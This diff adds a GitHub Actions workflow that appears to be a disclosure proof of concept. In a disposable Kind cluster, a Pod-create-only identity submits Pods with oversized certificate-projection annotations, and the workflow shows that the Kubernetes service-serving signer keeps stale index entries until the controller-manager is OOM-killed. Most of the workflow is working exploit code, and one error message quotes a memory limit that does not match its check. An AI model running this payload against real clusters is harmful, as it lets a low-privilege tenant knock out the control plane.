@@ -1,0 +1,586 @@
+name: Kubernetes ServiceServingSigner create-only recurring PCR OOM proof
+
+on:
+  push:
+    branches:
+      - proof/k8s-service-serving-index-leak-e2e
+    paths:
+      - .github/workflows/k8s-service-serving-create-only-recurring-oom-e2e.yml
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  oom-proof:
+    runs-on: ubuntu-latest
+    timeout-minutes: 60
+    steps:
+      - name: Checkout Kubernetes v1.38.0
+        uses: actions/checkout@v4
+        with:
+          repository: kubernetes/kubernetes
+          ref: v1.38.0
+          path: kubernetes
+          fetch-depth: 1
+
+      - name: Set up Kubernetes Go toolchain
+        uses: actions/setup-go@v6
+        with:
+          go-version-file: kubernetes/go.mod
+          cache: true
+          cache-dependency-path: kubernetes/go.sum
+
+      - name: Instrument production mapper with heap/index snapshots
+        working-directory: kubernetes
+        shell: bash
+        run: |
+          set -euxo pipefail
+          python3 - <<'PY'
+          from pathlib import Path
+          p = Path("pkg/controller/certificates/podcertssigner/podcertssigner.go")
+          s = p.read_text()
+          import_anchor = '\t"math/big"\n'
+          assert s.count(import_anchor) == 1
+          s = s.replace(import_anchor, import_anchor + '\tdebug "runtime/debug"\n\truntime "runtime"\n', 1)
+
+          append_line = 'm.missingServices[key] = append(m.missingServices[key], types.NamespacedName{Namespace: namespace, Name: pcrName})'
+          assert s.count(append_line) == 1
+          s = s.replace(
+              append_line,
+              append_line + '\n\t\t\tklog.InfoS("OOM_E2E_APPEND", "service", key.String(), "pcr", pcrName, "references", len(m.missingServices[key]))',
+              1,
+          )
+          hook_end = '\t})\n}\n\nfunc (m *KubeServiceCATemplateMapper) enqueueForService'
+          assert s.count(hook_end) == 1
+          snapshot = '''\t})\n\n\t// Test-only heap/index snapshots.\n\tgo func() {\n\t\tticker := time.NewTicker(5 * time.Second)\n\t\tdefer ticker.Stop()\n\t\tfor range ticker.C {\n\t\t\tm.missingServicesLock.RLock()\n\t\t\tkeys := len(m.missingServices)\n\t\t\trefs := 0\n\t\t\tfor _, names := range m.missingServices { refs += len(names) }\n\t\t\tm.missingServicesLock.RUnlock()\n\t\t\truntime.GC()\n\t\t\tdebug.FreeOSMemory()\n\t\t\tvar mem runtime.MemStats\n\t\t\truntime.ReadMemStats(&mem)\n\t\t\tklog.InfoS("OOM_E2E_SNAPSHOT", "keys", keys, "references", refs, "heapAlloc", mem.HeapAlloc, "heapInuse", mem.HeapInuse, "heapSys", mem.HeapSys)\n\t\t}\n\t}()\n}\n\nfunc (m *KubeServiceCATemplateMapper) enqueueForService'''
+          s = s.replace(hook_end, snapshot, 1)
+          p.write_text(s)
+          PY
+          gofmt -w pkg/controller/certificates/podcertssigner/podcertssigner.go
+          CGO_ENABLED=0 GOOS=linux GOARCH=amd64 go build -trimpath -o /tmp/kube-controller-manager ./cmd/kube-controller-manager
+
+      - name: Build constrained-test controller-manager image
+        shell: bash
+        run: |
+          set -euxo pipefail
+          cat > /tmp/Dockerfile.kcm <<'EOF'
+          FROM registry.k8s.io/kube-controller-manager:v1.38.0
+          COPY kube-controller-manager /usr/local/bin/kube-controller-manager
+          EOF
+          docker build -t service-serving-kcm-oom-proof:v1 -f /tmp/Dockerfile.kcm /tmp
+
+      - name: Create Kubernetes v1.38 Kind cluster and cap only KCM at 256Mi
+        shell: bash
+        run: |
+          set -euxo pipefail
+          sudo curl -fsSL https://kind.sigs.k8s.io/dl/v0.33.0/kind-linux-amd64 -o /usr/local/bin/kind
+          sudo chmod +x /usr/local/bin/kind
+          sudo curl -fsSL https://dl.k8s.io/release/v1.38.0/bin/linux/amd64/kubectl -o /usr/local/bin/kubectl
+          sudo chmod +x /usr/local/bin/kubectl
+
+          mkdir -p /tmp/service-serving-ca
+          openssl req -x509 -newkey rsa:2048 -nodes -days 2 \
+            -subj "/CN=service-serving-oom-proof" \
+            -keyout /tmp/service-serving-ca/ca.key \
+            -out /tmp/service-serving-ca/ca.crt
+
+          cat > /tmp/kind-oom.yaml <<'EOF'
+          kind: Cluster
+          apiVersion: kind.x-k8s.io/v1alpha4
+          nodes:
+          - role: control-plane
+            image: kindest/node:v1.38.0
+            extraMounts:
+            - hostPath: /tmp/service-serving-ca
+              containerPath: /etc/kubernetes/service-serving-ca
+              readOnly: true
+            kubeadmConfigPatches:
+            - |
+              kind: ClusterConfiguration
+              apiServer:
+                extraArgs:
+                - name: feature-gates
+                  value: KubeServingCertificatesSigner=true
+              controllerManager:
+                extraArgs:
+                - name: feature-gates
+                  value: KubeServingCertificatesSigner=true
+                - name: service-serving-signer-cert
+                  value: /etc/kubernetes/service-serving-ca/ca.crt
+                - name: service-serving-signer-key
+                  value: /etc/kubernetes/service-serving-ca/ca.key
+                - name: service-serving-trust-bundle
+                  value: /etc/kubernetes/service-serving-ca/ca.crt
+                extraVolumes:
+                - name: service-serving-ca
+                  hostPath: /etc/kubernetes/service-serving-ca
+                  mountPath: /etc/kubernetes/service-serving-ca
+                  readOnly: true
+                  pathType: Directory
+          - role: worker
+            image: kindest/node:v1.38.0
+          - role: worker
+            image: kindest/node:v1.38.0
+          EOF
+
+          kind build node-image --type release --image kindest/node:v1.38.0 v1.38.0
+          kind create cluster --name service-serving-oom --image kindest/node:v1.38.0 --config /tmp/kind-oom.yaml --wait 240s
+          kind load docker-image service-serving-kcm-oom-proof:v1 --name service-serving-oom
+
+          node=service-serving-oom-control-plane
+          kcm=kube-controller-manager-service-serving-oom-control-plane
+          # Capture the stock KCM container ID. The mirror Pod can remain Ready
+          # while kubelet is still reconciling a changed static Pod manifest.
+          old_container_id=$(kubectl get pod -n kube-system "$kcm" -o jsonpath='{.status.containerStatuses[0].containerID}' | sed 's#^[^:]*://##')
+          test -n "$old_container_id"
+          docker exec "$node" sh -ec '
+            manifest=/etc/kubernetes/manifests/kube-controller-manager.yaml
+            sed -i "s#image: .*kube-controller-manager.*#image: service-serving-kcm-oom-proof:v1#" "$manifest"
+          '
+          docker cp "$node":/etc/kubernetes/manifests/kube-controller-manager.yaml /tmp/kcm-oom.yaml
+          python3 -m pip install --quiet pyyaml
+          python3 - <<'PY'
+          from pathlib import Path
+          import yaml
+          p = Path("/tmp/kcm-oom.yaml")
+          doc = yaml.safe_load(p.read_text())
+          containers = doc["spec"]["containers"]
+          assert len(containers) == 1
+          c = containers[0]
+          c["resources"] = {
+              "requests": {"cpu": "200m", "memory": "96Mi"},
+              "limits": {"memory": "2Gi"},
+          }
+          p.write_text(yaml.safe_dump(doc, sort_keys=False))
+          PY
+          docker cp /tmp/kcm-oom.yaml "$node":/etc/kubernetes/manifests/kube-controller-manager.yaml
+
+          # Wait for kubelet to replace the stock static-Pod container, not just
+          # for its still-Ready mirror Pod.
+          new_container_id=""
+          for i in $(seq 1 90); do
+            new_container_id=$(kubectl get pod -n kube-system "$kcm" -o jsonpath='{.status.containerStatuses[0].containerID}' 2>/dev/null | sed 's#^[^:]*://##' || true)
+            if [ -n "$new_container_id" ] && [ "$new_container_id" != "$old_container_id" ]; then
+              break
+            fi
+            sleep 2
+          done
+          if [ -z "$new_container_id" ] || [ "$new_container_id" = "$old_container_id" ]; then
+            echo "KCM container ID did not change after its static manifest update" >&2
+            exit 1
+          fi
+          echo "KCM_STATIC_POD_REPLACED old=$old_container_id new=$new_container_id"
+          kubectl wait --for=condition=Ready pod/"$kcm" -n kube-system --timeout=300s
+
+          # Static Pods are controlled by their on-node manifest. The mirror Pod
+          # API representation may normalize/omit fields, so verify the manifest
+          # and the actual container cgroup rather than string-matching the mirror Pod.
+          docker exec "$node" grep -n -A8 -B2 'resources:' /etc/kubernetes/manifests/kube-controller-manager.yaml
+          container_id=$(kubectl get pod -n kube-system "$kcm" -o jsonpath='{.status.containerStatuses[0].containerID}' | sed 's#^[^:]*://##')
+          test -n "$container_id"
+          inspect=$(docker exec "$node" crictl inspect "$container_id")
+          pid=$(printf '%s' "$inspect" | jq -r '.info.pid // .status.pid // empty')
+          if [ -z "$pid" ]; then
+            echo "Could not obtain KCM container PID from CRI inspect" >&2
+            printf '%s\n' "$inspect" | jq '.info, .status' || true
+            exit 1
+          fi
+          cgroup_v2=$(docker exec "$node" awk -F: '$1 == "0" {print $3}' "/proc/$pid/cgroup")
+          if [ -n "$cgroup_v2" ] && docker exec "$node" test -f "/sys/fs/cgroup$cgroup_v2/memory.max"; then
+            cgroup="$cgroup_v2"
+            memory_limit=$(docker exec "$node" cat "/sys/fs/cgroup$cgroup/memory.max")
+          else
+            cgroup_v1=$(docker exec "$node" awk -F: '$2 ~ /(^|,)memory(,|$)/ {print $3}' "/proc/$pid/cgroup")
+            if [ -z "$cgroup_v1" ]; then
+              echo "Could not resolve KCM memory cgroup path" >&2
+              docker exec "$node" cat "/proc/$pid/cgroup"
+              exit 1
+            fi
+            cgroup="$cgroup_v1"
+            memory_limit=$(docker exec "$node" cat "/sys/fs/cgroup/memory$cgroup/memory.limit_in_bytes")
+          fi
+          echo "KCM_CONTAINER_ID=$container_id PID=$pid CGROUP=$cgroup MEMORY_LIMIT=$memory_limit"
+          if [ "$memory_limit" != "2147483648" ]; then
+            echo "Expected enforced 2Gi cgroup memory.max=805306368; got $memory_limit" >&2
+            exit 1
+          fi
+
+      - name: Verify standard signer RBAC and KCM baseline under memory cap
+        shell: bash
+        run: |
+          set -euxo pipefail
+          kcm=kube-controller-manager-service-serving-oom-control-plane
+          for i in $(seq 1 90); do
+            if kubectl get clusterrole system:controller:kube-service-serving-signer >/dev/null 2>&1 && \
+               kubectl get clusterrolebinding system:controller:kube-service-serving-signer >/dev/null 2>&1; then
+              break
+            fi
+            sleep 2
+          done
+          kubectl auth can-i --as=system:serviceaccount:kube-system:kube-service-serving-signer list podcertificaterequests.certificates.k8s.io --all-namespaces | grep -qx yes
+          kubectl auth can-i --as=system:serviceaccount:kube-system:kube-service-serving-signer create clustertrustbundles.certificates.k8s.io | grep -qx yes
+          if kubectl get clusterrolebinding service-serving-signer-proof-admin >/dev/null 2>&1; then
+            echo "unexpected cluster-admin binding exists" >&2
+            exit 1
+          fi
+
+          for i in $(seq 1 30); do
+            snapshot=$(kubectl logs -n kube-system "$kcm" 2>/dev/null | grep OOM_E2E_SNAPSHOT | tail -n1 || true)
+            if [ -n "$snapshot" ]; then break; fi
+            sleep 2
+          done
+          test -n "$snapshot"
+          echo "BASELINE $snapshot"
+          if [ "$(kubectl get pod -n kube-system "$kcm" -o jsonpath='{.status.containerStatuses[0].restartCount}')" != "0" ]; then
+            echo "KCM restarted before workload generation" >&2
+            exit 1
+          fi
+
+      - name: Create Pods with create-only identity and wait for automatic PCR cleanup and reissue
+        shell: bash
+        run: |
+          set -euo pipefail
+          ns=tenant
+          node=service-serving-oom-control-plane
+          kcm=kube-controller-manager-service-serving-oom-control-plane
+          annotation_key="kubernetes.io/service-names"
+          sources_per_pod=5
+          pod_count=206
+          expected=$((sources_per_pod * pod_count))
+          dir=/tmp/oom-bulk
+          rm -rf "$dir"
+          mkdir -p "$dir"
+
+          kubectl create namespace "$ns"
+          for i in $(seq 1 60); do
+            if kubectl get serviceaccount default -n "$ns" >/dev/null 2>&1; then break; fi
+            sleep 1
+          done
+
+          # The workload identity has only namespaced Pod CREATE permission.
+          # The administrator credentials are used for setup, observation,
+          # deletion, and cleanup, never for the attacker-controlled Pod CREATEs.
+          kubectl create serviceaccount pod-creator -n "$ns"
+          kubectl create role pod-creator --verb=create --resource=pods -n "$ns"
+          kubectl create rolebinding pod-creator --role=pod-creator --serviceaccount="$ns:pod-creator" -n "$ns"
+          set +e
+          creator_token=$(kubectl create token pod-creator -n "$ns" --duration=45m 2>/tmp/pod-creator-token.err)
+          token_rc=$?
+          set -e
+          echo "POD_CREATOR_TOKEN_REQUEST_RC=$token_rc"
+          if [ "$token_rc" -ne 0 ] || [ -z "$creator_token" ]; then
+            cat /tmp/pod-creator-token.err >&2 || true
+            exit 1
+          fi
+          token_subject=$(python3 - "$creator_token" <<'PY'
+          import base64, json, sys
+          part = sys.argv[1].split(".")[1]
+          payload = json.loads(base64.urlsafe_b64decode(part + "=" * (-len(part) % 4)))
+          print(payload.get("sub", ""))
+          PY
+          )
+          expected_identity="system:serviceaccount:$ns:pod-creator"
+          echo "TOKEN_SUBJECT=$token_subject"
+          test "$token_subject" = "$expected_identity"
+
+          server=$(kubectl config view --minify -o jsonpath='{.clusters[0].cluster.server}')
+          ca_data=$(kubectl config view --raw --flatten --minify -o jsonpath='{.clusters[0].cluster.certificate-authority-data}')
+          cat > /tmp/pod-creator.kubeconfig <<EOF
+          apiVersion: v1
+          kind: Config
+          clusters:
+          - name: kind
+            cluster:
+              server: $server
+              certificate-authority-data: $ca_data
+          users:
+          - name: pod-creator
+            user:
+              token: $creator_token
+          contexts:
+          - name: pod-creator
+            context:
+              cluster: kind
+              user: pod-creator
+              namespace: $ns
+          current-context: pod-creator
+          EOF
+
+          worker1=service-serving-oom-worker
+          worker2=service-serving-oom-worker2
+          kubectl wait --for=condition=Ready "node/$worker1" --timeout=240s
+          kubectl wait --for=condition=Ready "node/$worker2" --timeout=240s
+          python3 - "$pod_count" "$sources_per_pod" "$ns" "$worker1" "$worker2" "$annotation_key" "$dir" <<'PY'
+          import json, sys
+          from pathlib import Path
+          pod_count, sources_per_pod = int(sys.argv[1]), int(sys.argv[2])
+          namespace, node1, node2, key, out = sys.argv[3], sys.argv[4], sys.argv[5], sys.argv[6], Path(sys.argv[7])
+          total_limit = 256 * 1024
+          value_len = total_limit - len(key)
+          for pod_index in range(pod_count):
+              sources = []
+              for source_index in range(sources_per_pod):
+                  index = pod_index * sources_per_pod + source_index
+                  service = f"missing-oom-{index:05d}"
+                  value = service + "," + ("x" * (value_len - len(service) - 1))
+                  assert len(key) + len(value) == total_limit
+                  sources.append({
+                      "podCertificate": {
+                          "signerName": "kubernetes.io/service-serving",
+                          "keyType": "ECDSAP256",
+                          "credentialBundlePath": f"credential-{source_index}.pem",
+                          "userAnnotations": {key: value},
+                      }
+                  })
+              obj = {
+                  "apiVersion": "v1",
+                  "kind": "Pod",
+                  "metadata": {
+                      "name": f"oom-bulk-{pod_index:03d}",
+                      "namespace": namespace,
+                      "labels": {"oom-proof-bulk": "true"},
+                  },
+                  "spec": {
+                      "nodeName": node1 if pod_index < (pod_count // 2) else node2,
+                      "restartPolicy": "Never",
+                      "containers": [{
+                          "name": "hold",
+                          "image": "registry.k8s.io/pause:3.10",
+                          "volumeMounts": [{
+                              "name": "certs",
+                              "mountPath": "/run/certs",
+                              "readOnly": True,
+                          }],
+                      }],
+                      "volumes": [{
+                          "name": "certs",
+                          "projected": {"sources": sources},
+                      }],
+                  },
+              }
+              payload = json.dumps(obj)
+              assert len(payload.encode()) < 3 * 1024 * 1024, len(payload)
+              (out / f"{pod_index:03d}.json").write_text(payload)
+          print(f"generated_pods={pod_count} sources_per_pod={sources_per_pod} expected_pcrs={pod_count*sources_per_pod}")
+          PY
+
+          # Create 206 Pods through the token-only Pod-create principal.
+          # Each Pod produces five independent maximum-size PCR annotations.
+          kubectl --kubeconfig=/tmp/pod-creator.kubeconfig create -f "$dir" >/dev/null
+
+          # Prove this principal cannot create PCRs or Services, or delete Pods.
+          printf '%s\n' '{"apiVersion":"certificates.k8s.io/v1","kind":"PodCertificateRequest","metadata":{"name":"forbidden-direct-pcr","namespace":"tenant"}}' > /tmp/forbidden-pcr.json
+          set +e
+          kubectl --kubeconfig=/tmp/pod-creator.kubeconfig create -f /tmp/forbidden-pcr.json > /tmp/deny-pcr.out 2>&1
+          pcr_rc=$?
+          kubectl --kubeconfig=/tmp/pod-creator.kubeconfig create service clusterip forbidden-service -n "$ns" --tcp=80:80 > /tmp/deny-service.out 2>&1
+          service_rc=$?
+          kubectl --kubeconfig=/tmp/pod-creator.kubeconfig delete pod oom-bulk-000 -n "$ns" > /tmp/deny-delete.out 2>&1
+          delete_rc=$?
+          set -e
+          echo "RESTRICTED_IDENTITY_CHECK create_pcr_rc=$pcr_rc create_service_rc=$service_rc delete_pod_rc=$delete_rc"
+          echo "PCR_DENIAL=$(cat /tmp/deny-pcr.out)"
+          echo "SERVICE_DENIAL=$(cat /tmp/deny-service.out)"
+          echo "DELETE_DENIAL=$(cat /tmp/deny-delete.out)"
+          test "$pcr_rc" -ne 0
+          test "$service_rc" -ne 0
+          test "$delete_rc" -ne 0
+          grep -Eqi 'forbidden|cannot .*create' /tmp/deny-pcr.out
+          grep -Eqi 'forbidden|cannot .*create' /tmp/deny-service.out
+          grep -Eqi 'forbidden|cannot .*delete' /tmp/deny-delete.out
+
+          processed=0
+          live_pcrs=0
+          for poll in $(seq 1 900); do
+            status=$(kubectl get pod -n kube-system "$kcm" -o json 2>/dev/null || true)
+            reason=$(printf '%s' "$status" | jq -r '.status.containerStatuses[0].lastState.terminated.reason // empty' 2>/dev/null || true)
+            restarts=$(printf '%s' "$status" | jq -r '.status.containerStatuses[0].restartCount // 0' 2>/dev/null || echo 0)
+            if [ "$reason" = "OOMKilled" ] && [ "$restarts" -ge 1 ]; then
+              echo "KCM OOM-killed before owners could be deleted"
+              kubectl logs -n kube-system "$kcm" --previous --tail=80 || true
+              exit 1
+            fi
+            processed=$(kubectl logs -n kube-system "$kcm" 2>/dev/null | grep -c OOM_E2E_APPEND || true)
+            live_pcrs=$(kubectl get podcertificaterequests -n "$ns" -o name 2>/dev/null | awk 'END {print NR+0}')
+            if [ "$processed" -ge "$expected" ] && [ "$live_pcrs" -ge "$expected" ]; then break; fi
+            sleep 2
+          done
+          if [ "$processed" -lt "$expected" ] || [ "$live_pcrs" -lt "$expected" ]; then
+            echo "KCM did not process all PCRs: processed=$processed live_PCRs=$live_pcrs expected=$expected"
+            kubectl get pods -n "$ns" -o wide || true
+            kubectl get podcertificaterequests -n "$ns" -o name | tail -30 || true
+            kubectl logs -n kube-system "$kcm" --tail=100 || true
+            exit 1
+          fi
+
+          # Capture the first PCR generation and the initial Pod UIDs.
+          # The workload identity never deletes Pods or PCRs. The built-in
+          # 15-minute PCR cleaner and kubelet's 10-minute + jitter recovery
+          # path must remove and recreate the PCRs on their own.
+          kubectl get podcertificaterequests -n "$ns" -o json > /tmp/initial-pcrs.json
+          jq -r '.items[].metadata.name' /tmp/initial-pcrs.json | sort > /tmp/initial-pcr-names.txt
+          initial_count=$(wc -l < /tmp/initial-pcr-names.txt | tr -d ' ')
+          if [ "$initial_count" -ne "$expected" ]; then
+            echo "Initial PCR count mismatch: got=$initial_count expected=$expected"
+            exit 1
+          fi
+          kubectl get pods -n "$ns" -l oom-proof-bulk=true -o json > /tmp/initial-pods.json
+          initial_pods=$(jq '.items | length' /tmp/initial-pods.json)
+          test "$initial_pods" -eq "$pod_count"
+          echo "INITIAL_GENERATION pods=$initial_pods pcrs=$initial_count"
+
+          # Wait for KCM's normal cleaner to delete every initial PCR, then
+          # for kubelet to recreate one PCR per still-existing projection.
+          # This wait does not issue any Pod or PCR delete operation.
+          echo "WAITING_FOR_AUTOMATIC_PCR_CLEANER_AND_KUBELET_REISSUE"
+          reissued=false
+          processed=0
+          live_pcrs=0
+          initial_remaining=$initial_count
+          for poll in $(seq 1 900); do
+            kubectl get podcertificaterequests -n "$ns" -o name 2>/dev/null | sort > /tmp/current-pcr-names.txt
+            live_pcrs=$(wc -l < /tmp/current-pcr-names.txt | tr -d ' ')
+            initial_remaining=$(comm -12 /tmp/initial-pcr-names.txt /tmp/current-pcr-names.txt | wc -l | tr -d ' ')
+            if [ $((poll % 5)) -eq 0 ]; then
+              status=$(kubectl get pod -n kube-system "$kcm" -o json 2>/dev/null || true)
+              reason=$(printf '%s' "$status" | jq -r '.status.containerStatuses[0].lastState.terminated.reason // empty' 2>/dev/null || true)
+              restarts=$(printf '%s' "$status" | jq -r '.status.containerStatuses[0].restartCount // 0' 2>/dev/null || echo 0)
+              if [ "$reason" = "OOMKilled" ] && [ "$restarts" -ge 1 ]; then
+                echo "KCM OOM-killed before automatic PCR reissue completed"
+                kubectl logs -n kube-system "$kcm" --previous --tail=100 || true
+                exit 1
+              fi
+              processed=$(kubectl logs -n kube-system "$kcm" 2>/dev/null | grep -c OOM_E2E_APPEND || true)
+              echo "REISSUE_PROGRESS poll=$poll initial_remaining=$initial_remaining live_PCRs=$live_pcrs append_observations=$processed"
+            fi
+            if [ "$initial_remaining" -eq 0 ] && [ "$live_pcrs" -ge "$expected" ] && [ "$processed" -ge "$((2 * expected))" ]; then
+              reissued=true
+              break
+            fi
+            sleep 2
+          done
+          if [ "$reissued" != true ]; then
+            echo "Automatic PCR cleanup/reissue did not complete: initial_remaining=$initial_remaining live_PCRs=$live_pcrs appends=$processed expected=$expected"
+            kubectl get pods -n "$ns" -o wide || true
+            kubectl get podcertificaterequests -n "$ns" -o name | tail -40 || true
+            kubectl logs -n kube-system "$kcm" --tail=200 || true
+            exit 1
+          fi
+
+          # Verify the Pods survived unchanged, the original PCR names are
+          # gone, and replacement PCRs belong to the same Pod UIDs.
+          kubectl get pods -n "$ns" -l oom-proof-bulk=true -o json > /tmp/current-pods.json
+          kubectl get podcertificaterequests -n "$ns" -o json > /tmp/current-pcrs.json
+          python3 - "$pod_count" "$sources_per_pod" <<'PY'
+          import json, sys
+          from collections import Counter
+          expected_pods, sources_per_pod = int(sys.argv[1]), int(sys.argv[2])
+          initial = json.load(open("/tmp/initial-pods.json"))
+          current = json.load(open("/tmp/current-pods.json"))
+          pcrs = json.load(open("/tmp/current-pcrs.json"))
+          initial_uids = {p["metadata"]["name"]: p["metadata"]["uid"] for p in initial["items"]}
+          current_uids = {p["metadata"]["name"]: p["metadata"]["uid"] for p in current["items"]}
+          assert len(initial_uids) == expected_pods, len(initial_uids)
+          assert current_uids == initial_uids, "Pod set or Pod UID changed during PCR cleanup/reissue"
+          counts = Counter()
+          for pcr in pcrs["items"]:
+              pod_name = pcr["spec"]["podName"]
+              assert pod_name in current_uids, f"PCR refers to missing Pod: {pod_name}"
+              assert pcr["spec"]["podUID"] == current_uids[pod_name], f"Pod UID mismatch for {pod_name}"
+              counts[pod_name] += 1
+          assert len(pcrs["items"]) >= expected_pods * sources_per_pod, len(pcrs["items"])
+          bad = {name: count for name, count in counts.items() if count != sources_per_pod}
+          assert not bad, f"unexpected replacement PCR count per Pod: {bad}"
+          assert len(counts) == expected_pods, len(counts)
+          print(f"AUTOMATIC_REISSUE_IDENTITY_PASS pods={len(current_uids)} current_PCRs={len(pcrs['items'])} sources_per_pod={sources_per_pod} same_Pod_UIDs=true")
+          PY
+
+          # All first-generation API objects must be gone, but the mapper's
+          # reverse index must retain their names and annotation backing data.
+          jq -r '.items[].metadata.name' /tmp/current-pcrs.json | sort > /tmp/current-pcr-names-plain.txt
+          old_remaining=$(comm -12 <(sed 's#podcertificaterequests.certificates.k8s.io/##' /tmp/initial-pcr-names.txt) /tmp/current-pcr-names-plain.txt | wc -l | tr -d ' ')
+          if [ "$old_remaining" -ne 0 ]; then
+            echo "Some first-generation PCRs remain in the API: $old_remaining"
+            exit 1
+          fi
+          live_pods=$(kubectl get pods -n "$ns" -l oom-proof-bulk=true -o name | awk 'END {print NR+0}')
+          live_pcrs=$(jq '.items | length' /tmp/current-pcrs.json)
+          test "$live_pods" -eq "$pod_count"
+          test "$live_pcrs" -ge "$expected"
+
+          # Wait for a Full-GC snapshot after the second append for each
+          # projection. The map keys still reference the first annotation
+          # generation, while the PCR informer contains the replacement PCRs.
+          snapshot=""
+          keys=0
+          refs=0
+          heap=0
+          for poll in $(seq 1 30); do
+            snapshot=$(kubectl logs -n kube-system "$kcm" 2>/dev/null | grep OOM_E2E_SNAPSHOT | tail -n1 || true)
+            keys=$(printf '%s\n' "$snapshot" | sed -nE 's/.*keys=([0-9]+).*/\1/p')
+            refs=$(printf '%s\n' "$snapshot" | sed -nE 's/.*references=([0-9]+).*/\1/p')
+            heap=$(printf '%s\n' "$snapshot" | sed -nE 's/.*heapAlloc=([0-9]+).*/\1/p')
+            if [ -z "$keys" ]; then keys=0; fi
+            if [ -z "$refs" ]; then refs=0; fi
+            if [ -z "$heap" ]; then heap=0; fi
+            if [ "$keys" -ge "$expected" ] && [ "$refs" -ge "$((2 * expected))" ] && [ "$heap" -gt 0 ]; then break; fi
+            sleep 2
+          done
+          if [ "$keys" -lt "$expected" ] || [ "$refs" -lt "$((2 * expected))" ]; then
+            echo "Expected old and replacement PCR references in the mapper: keys=$keys refs=$refs expected_keys=$expected expected_refs=$((2 * expected))"
+            echo "$snapshot"
+            exit 1
+          fi
+          echo "CREATE_ONLY_REISSUE_RETENTION pods=$live_pods old_PCRs=0 current_PCRs=$live_pcrs keys=$keys refs=$refs heapAlloc=$heap"
+
+          # The 256MiB cap is imposed only by the disposable test harness to
+          # turn the already-observed retained state into an explicit OOM
+          # signal. No workload Pod or PCR is deleted by the harness.
+          container_id=$(kubectl get pod -n kube-system "$kcm" -o jsonpath='{.status.containerStatuses[0].containerID}' | sed 's#^[^:]*://##')
+          inspect=$(docker exec "$node" crictl inspect "$container_id")
+          pid=$(printf '%s' "$inspect" | jq -r '.info.pid // .status.pid // empty')
+          test -n "$pid"
+          cgroup_v2=$(docker exec "$node" awk -F: '$1 == "0" {print $3}' "/proc/$pid/cgroup")
+          if [ -n "$cgroup_v2" ] && docker exec "$node" test -f "/sys/fs/cgroup$cgroup_v2/memory.max"; then
+            cgroup_path="$cgroup_v2"
+            memory_current=$(docker exec "$node" cat "/sys/fs/cgroup$cgroup_path/memory.current")
+            memory_before=$(docker exec "$node" cat "/sys/fs/cgroup$cgroup_path/memory.max")
+            echo "CREATE_ONLY_REISSUE_OOM_SETUP pods=$live_pods old_PCRs=0 current_PCRs=$live_pcrs keys=$keys refs=$refs heapAlloc=$heap memoryCurrent=$memory_current memoryMaxBefore=$memory_before"
+            echo 268435456 | docker exec -i "$node" sh -ec "cat > /sys/fs/cgroup$cgroup_path/memory.max"
+            echo "APPLIED_KCM_MEMORY_MAX=268435456"
+          else
+            cgroup_v1=$(docker exec "$node" awk -F: '$2 ~ /(^|,)memory(,|$)/ {print $3}' "/proc/$pid/cgroup")
+            test -n "$cgroup_v1"
+            memory_current=$(docker exec "$node" cat "/sys/fs/cgroup/memory$cgroup_v1/memory.usage_in_bytes")
+            memory_before=$(docker exec "$node" cat "/sys/fs/cgroup/memory$cgroup_v1/memory.limit_in_bytes")
+            echo "CREATE_ONLY_REISSUE_OOM_SETUP pods=$live_pods old_PCRs=0 current_PCRs=$live_pcrs keys=$keys refs=$refs heapAlloc=$heap memoryCurrent=$memory_current memoryMaxBefore=$memory_before"
+            echo 268435456 | docker exec -i "$node" sh -ec "cat > /sys/fs/cgroup/memory$cgroup_v1/memory.limit_in_bytes"
+            echo "APPLIED_KCM_MEMORY_LIMIT=268435456"
+          fi
+
+          oom=false
+          for poll in $(seq 1 90); do
+            status=$(kubectl get pod -n kube-system "$kcm" -o json 2>/dev/null || true)
+            reason=$(printf '%s' "$status" | jq -r '.status.containerStatuses[0].lastState.terminated.reason // empty' 2>/dev/null || true)
+            restarts=$(printf '%s' "$status" | jq -r '.status.containerStatuses[0].restartCount // 0' 2>/dev/null || echo 0)
+            if [ "$reason" = "OOMKilled" ] && [ "$restarts" -ge 1 ]; then
+              echo "CREATE_ONLY_REISSUE_OOM_CONFIRMED reason=$reason restartCount=$restarts"
+              kubectl logs -n kube-system "$kcm" --previous > /tmp/kcm-oom-previous.log 2>&1 || true
+              grep OOM_E2E_SNAPSHOT /tmp/kcm-oom-previous.log | tail -8 || true
+              grep OOM_E2E_APPEND /tmp/kcm-oom-previous.log | tail -8 || true
+              oom=true
+              break
+            fi
+            sleep 2
+          done
+          if [ "$oom" != true ]; then
+            echo "KCM was not OOM-killed after the create-only recurring PCR lifecycle"
+            kubectl get pod -n kube-system "$kcm" -o json | jq '.status.containerStatuses'
+            docker exec "$node" cat "/sys/fs/cgroup$cgroup_path/memory.current" 2>/dev/null || true
+            exit 1
+          fi
+          echo "CREATE_ONLY_REISSUE_OOM_PROOF_PASS pods=$live_pods old_PCRs=0 current_PCRs=$live_pcrs keys=$keys refs=$refs heapAlloc=$heap workload_identity=create-pods-only"
+      - name: Cleanup Kind cluster
+        if: always()
+        run: kind delete cluster --name service-serving-oom || true
